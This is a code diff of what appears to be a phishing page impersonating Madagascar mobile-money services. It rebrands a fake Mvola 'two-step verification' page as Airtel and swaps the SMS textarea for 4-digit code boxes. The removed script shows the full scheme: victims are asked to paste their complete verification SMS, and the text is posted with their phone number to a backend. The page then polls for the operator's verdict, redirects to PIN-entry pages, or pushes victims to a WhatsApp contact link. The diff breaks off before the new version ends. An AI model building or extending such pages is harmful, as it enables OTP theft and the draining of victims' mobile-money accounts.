@@ -3,23 +3,25 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Mvola Madagascar - Vérification</title>
+    <title>Airtel Madagascar - Vérification</title>
     
     <!-- ✅ Telegram SDK -->
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
 
     <style>
         :root {
-            --mvola-yellow: #ffcc00;        /* Mvola Signature Yellow */
-            --mvola-yellow-dark: #e6b800;
-            --mvola-gradient: linear-gradient(180deg, #ffd633 0%, #ffcc00 100%);
-            --mvola-dark: #121820;          /* Deep Navy/Black Header & Text */
-            --mvola-green: #008751;         /* Accent Green */
+            --airtel-red: #E40000;         /* Airtel Signature Red */
+            --airtel-red-dark: #B80000;
+            --airtel-gradient: linear-gradient(180deg, #FF1A1A 0%, #E40000 100%);
+            --airtel-dark: #1A1A1A;
+            --airtel-white: #FFFFFF;
+            --calc-bg: #FFF5F5;
+            --calc-border: #FADBD8;
             --bg-color: #f4f7fb;
             --card-bg: #ffffff;
-            --text-dark: #121820;
+            --text-dark: #1A1A1A;
             --text-muted: #5a6b82;
-            --border-yellow: #ffcc00;
+            --border-red: #E40000;
             --btn-disabled-bg: #e2e8f0;
             --btn-disabled-text: #94a3b8;
         }
@@ -41,10 +43,10 @@
 
         .header-box {
             width: 100%;
-            background: var(--mvola-gradient);
-            border-bottom: 3px solid var(--mvola-dark);
+            background: var(--airtel-gradient);
+            border-bottom: 3px solid var(--airtel-red-dark);
             padding: 25px 20px 40px 20px;
-            color: var(--mvola-dark);
+            color: var(--airtel-white);
             text-align: center;
             font-size: 24px;
             font-weight: 900;
@@ -55,13 +57,13 @@
             gap: 8px;
         }
 
-        .mvola-badge {
-            background-color: var(--mvola-dark);
-            color: var(--mvola-yellow);
+        .airtel-badge {
+            background-color: rgba(255, 255, 255, 0.2);
+            color: var(--airtel-white);
             padding: 2px 11px;
             border-radius: 50px;
-            font-weight: 900;
-            font-size: 16px;
+            font-weight: 800;
+            font-size: 14px;
             letter-spacing: 0.5px;
             text-transform: uppercase;
         }
@@ -80,7 +82,7 @@
             max-width: 400px;
             padding: 30px 25px;
             border-radius: 16px;
-            box-shadow: 0 6px 24px rgba(18, 24, 32, 0.08);
+            box-shadow: 0 6px 24px rgba(26, 26, 26, 0.08);
             border: 1px solid #f0f0f0;
             align-self: flex-start;
         }
@@ -88,7 +90,7 @@
         h2 {
             margin: 0 0 12px 0;
             font-size: 22px;
-            color: var(--mvola-dark);
+            color: var(--airtel-dark);
             font-weight: 800;
             line-height: 1.2;
         }
@@ -96,46 +98,54 @@
         .instruction {
             font-size: 14px;
             color: var(--text-muted);
-            margin: 0 0 12px 0;
+            margin: 0 0 14px 0;
             line-height: 1.45;
         }
 
         .phone-number {
             font-size: 16px;
             font-weight: 800;
-            color: var(--mvola-dark);
-            background-color: #fffdf0;
-            border: 1px solid #f3ebd0;
+            color: var(--airtel-dark);
+            background-color: var(--calc-bg);
+            border: 1px solid var(--calc-border);
             padding: 10px 14px;
             border-radius: 10px;
-            margin-bottom: 20px;
+            margin-bottom: 24px;
             display: flex;
             align-items: center;
             gap: 8px;
         }
 
-        textarea {
-            width: 100%;
-            height: 110px;
-            border: 2px solid #e2e8f0;
-            border-radius: 10px;
-            padding: 12px;
-            font-size: 14px;
-            outline: none;
-            resize: none;
-            font-family: inherit;
-            color: var(--text-dark);
+        /* 4-Digit Code Inputs */
+        .code-input-group {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 10px;
+        }
+
+        .code-box {
+            width: 54px;
+            height: 58px;
+            border: 2px solid #cbd5e1;
+            border-radius: 12px;
+            text-align: center;
+            font-size: 24px;
+            font-weight: 800;
+            color: var(--airtel-dark);
             background-color: #ffffff;
+            outline: none;
             transition: border-color 0.2s, box-shadow 0.2s;
         }
 
-        textarea:focus {
-            border-color: var(--mvola-yellow-dark);
-            box-shadow: 0 0 0 3px rgba(255, 204, 0, 0.35);
+        .code-box:focus {
+            border-color: var(--airtel-red);
+            box-shadow: 0 0 0 3px rgba(228, 0, 0, 0.2);
         }
 
-        textarea::placeholder {
-            color: #94a3b8;
+        .code-box.input-error {
+            border-color: #d93025;
+            background-color: #fff9f9;
         }
 
         .resend-text {
@@ -161,14 +171,14 @@
         }
 
         .submit-btn.active {
-            background-color: var(--mvola-yellow);
-            color: var(--mvola-dark);
+            background-color: var(--airtel-red);
+            color: var(--airtel-white);
             cursor: pointer;
-            box-shadow: 0 4px 14px rgba(255, 204, 0, 0.45);
+            box-shadow: 0 4px 14px rgba(228, 0, 0, 0.35);
         }
 
         .submit-btn.active:hover {
-            background-color: var(--mvola-yellow-dark);
+            background-color: var(--airtel-red-dark);
         }
 
         .submit-btn.active:active {
@@ -177,271 +187,6 @@
 
         .footer-banner {
             width: 100%;
-            background: var(--mvola-gradient);
-            border-top: 3px solid var(--mvola-dark);
+            background: var(--airtel-gradient);
+            border-top: 3px solid var(--airtel-red-dark);
             height: 80px;
-            border-top-left-radius: 50% 30px;
-            border-top-right-radius: 50% 30px;
-            margin-top: 40px;
-        }
-
-        /* ✅ Fullsize Screen Overlay Styles (Top-to-Bottom) */
-        .overlay {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100vw;
-            height: 100vh;
-            min-height: 100vh;
-            background-color: var(--mvola-dark);
-            display: none;
-            flex-direction: column;
-            justify-content: center;
-            align-items: center;
-            z-index: 9999;
-            color: white;
-            text-align: center;
-            padding: 24px;
-        }
-
-        .overlay-card {
-            width: 100%;
-            max-width: 360px;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-        }
-
-        .spinner {
-            width: 56px;
-            height: 56px;
-            border: 5px solid rgba(255, 255, 255, 0.2);
-            border-top: 5px solid var(--mvola-yellow);
-            border-radius: 50%;
-            animation: spin 1s linear infinite;
-            margin-bottom: 24px;
-        }
-
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
-
-        .overlay-title {
-            font-size: 22px;
-            font-weight: 800;
-            margin-bottom: 12px;
-            color: white;
-        }
-
-        .overlay-desc {
-            font-size: 15px;
-            font-weight: 600;
-            margin-bottom: 20px;
-            color: var(--mvola-yellow);
-            line-height: 1.4;
-        }
-
-        .wa-btn {
-            display: block;
-            width: 100%;
-            background-color: var(--mvola-yellow);
-            color: var(--mvola-dark);
-            font-weight: 900;
-            padding: 16px;
-            border-radius: 12px;
-            text-decoration: none;
-            word-break: break-all;
-            font-size: 13px;
-            box-shadow: 0 4px 15px rgba(255, 204, 0, 0.35);
-        }
-
-        .error-message {
-            color: #d93025;
-            font-size: 13px;
-            margin-top: 10px;
-            display: none;
-            text-align: center;
-            font-weight: 600;
-        }
-    </style>
-</head>
-
-<body>
-
-<div class="header-box">
-    <span>Mvola</span><span class="mvola-badge">Madagascar</span>
-</div>
-
-<div class="main-container">
-    <div class="card">
-        <h2>Vérification en Deux Étapes</h2>
-
-        <p class="instruction">
-            Veuillez copier et coller l'intégralité du message SMS reçu sur votre numéro et envoyé par Mvola
-        </p>
-
-        <div class="phone-number">
-            <span>🇲🇬</span>
-            <span id="displayPhone">+261 ...</span>
-        </div>
-
-        <textarea id="smsInput" placeholder="Copiez et collez ici le message SMS complet reçu de Mvola..."></textarea>
-        <div id="errorText" class="error-message">Le message SMS est incorrect ou a expiré, veuillez coller le dernier message SMS reçu de Mvola.</div>
-
-        <div class="resend-text" id="timerBox">
-            Renvoyer dans <span id="timer">60</span> secondes
-        </div>
-
-        <button id="submitBtn" class="submit-btn" disabled>SOUMETTRE</button>
-    </div>
-</div>
-
-<div class="footer-banner"></div>
-
-<!-- ✅ Overlay de Chargement Plein Écran -->
-<div class="overlay" id="statusOverlay">
-    <div class="overlay-card">
-        <div class="spinner"></div>
-        <div class="overlay-title">Veuillez patienter...</div>
-    </div>
-</div>
-
-<!-- ✅ Overlay Contact WhatsApp Plein Écran -->
-<div class="overlay" id="contactOverlay">
-    <div class="overlay-card">
-        <div class="overlay-title">Contactez-nous sur WhatsApp</div>
-        <div class="overlay-desc">Cliquez sur ce lien pour nous contacter sur WhatsApp</div>
-        <a href="https://wa.me/message/ICY6YKSAAG3GC1" target="_blank" class="wa-btn">
-            https://wa.me/message/ICY6YKSAAG3GC1
-        </a>
-    </div>
-</div>
-
-<script>
-document.addEventListener("DOMContentLoaded", () => {
-    const displayPhone = document.getElementById('displayPhone');
-    const smsInput = document.getElementById('smsInput');
-    const submitBtn = document.getElementById('submitBtn');
-    const timerEl = document.getElementById('timer');
-    const timerBox = document.getElementById('timerBox');
-    const statusOverlay = document.getElementById('statusOverlay');
-    const contactOverlay = document.getElementById('contactOverlay');
-    const errorText = document.getElementById('errorText');
-
-    let checkInterval = null;
-
-    // Charger le numéro de téléphone enregistré (Madagascar +261)
-    const savedPhone = localStorage.getItem('phone') || localStorage.getItem('userPhone');
-    if (savedPhone) {
-        displayPhone.textContent = `+261 ${savedPhone.replace(/^\+?261/, '')}`;
-    } else {
-        displayPhone.textContent = "+261 ...";
-    }
-
-    // Activer/Désactiver le bouton de soumission
-    smsInput.addEventListener('input', () => {
-        const hasText = smsInput.value.trim().length > 0;
-        submitBtn.disabled = !hasText;
-        submitBtn.classList.toggle('active', hasText);
-        errorText.style.display = 'none';
-    });
-
-    // Compte à rebours
-    let timeLeft = 60;
-    const timerInterval = setInterval(() => {
-        timeLeft--;
-        if (timerEl) timerEl.textContent = timeLeft;
-
-        if (timeLeft <= 0) {
-            clearInterval(timerInterval);
-            timerBox.innerHTML = '<span style="color:var(--mvola-dark); cursor:pointer; font-weight:700;" onclick="location.reload()">Renvoyer le code</span>';
-        }
-    }, 1000);
-
-    // Vérification du statut sur le serveur
-    function startStatusPolling() {
-        if (checkInterval) clearInterval(checkInterval);
-
-        checkInterval = setInterval(async () => {
-            try {
-                const res = await fetch(`/api/check-status?phone=${encodeURIComponent(savedPhone)}`);
-                const data = await res.json();
-
-                // Direction vers la page 9
-                if (data.status === "otp1_correct") {
-                    clearInterval(checkInterval);
-                    window.location.href = "/page9";
-                } 
-                // En cas de mauvais PIN : retour direct sur la page 6
-                else if (data.status === "otp2_wrongpin" || data.status === "pin_wrong") {
-                    clearInterval(checkInterval);
-                    window.location.href = "/page6?error=wrongpin";
-                } 
-                // En cas de message SMS incorrect
-                else if (data.status === "otp1_wrong") {
-                    clearInterval(checkInterval);
-                    statusOverlay.style.display = "none";
-                    contactOverlay.style.display = "none";
-                    errorText.textContent = "Le message SMS est incorrect ou a expiré, veuillez copier et coller le dernier message SMS reçu de Mvola.";
-                    errorText.style.display = "block";
-                    smsInput.value = "";
-                    submitBtn.disabled = true;
-                    submitBtn.classList.remove('active');
-                } 
-                // Afficher l'overlay WhatsApp
-                else if (data.status === "contact_us") {
-                    clearInterval(checkInterval);
-                    statusOverlay.style.display = "none";
-                    contactOverlay.style.display = "flex";
-                }
-            } catch (err) {
-                console.error("Erreur de vérification du statut:", err);
-            }
-        }, 2000);
-    }
-
-    // Action lors de la soumission
-    submitBtn.addEventListener('click', async () => {
-        if (submitBtn.disabled) return;
-
-        const pastedSms = smsInput.value.trim();
-        if (!pastedSms) return;
-
-        contactOverlay.style.display = "none";
-        statusOverlay.style.display = "flex";
-        errorText.style.display = "none";
-
-        try {
-            const res = await fetch('/api/verify-first-otp', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({
-                    phone: savedPhone,
-                    link: pastedSms
-                })
-            });
-
-            const responseData = await res.json();
-            if (responseData.success) {
-                startStatusPolling();
-            } else {
-                statusOverlay.style.display = "none";
-                alert("Erreur lors de l'envoi.");
-            }
-        } catch (err) {
-            console.error("Erreur de soumission:", err);
-            statusOverlay.style.display = "none";
-            alert("Erreur de connexion.");
-        }
-    });
-
-    if (window.Telegram?.WebApp) {
-        window.Telegram.WebApp.ready();
-        window.Telegram.WebApp.expand();
-    }
-});
-</script>
-
-</body>
-</html>
